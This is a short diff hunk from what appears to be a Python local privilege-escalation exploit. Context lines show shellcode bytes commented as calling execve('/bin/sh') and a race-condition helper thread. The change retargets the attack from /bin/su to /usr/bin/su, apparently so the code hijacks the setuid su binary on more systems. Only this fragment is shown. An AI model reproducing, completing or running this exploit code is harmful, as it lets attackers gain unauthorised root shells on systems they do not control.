@@ -61,7 +61,7 @@ PAYLOAD = bytes.fromhex(
     "0f05"                  # syscall               -> execve("/bin/sh", argv, NULL)
 )
 
-TARGET = "/bin/su"
+TARGET = "/usr/bin/su"
 
 # Switch the GIL often so the race-route helper thread can interleave tightly.
 sys.setswitchinterval(1e-6)
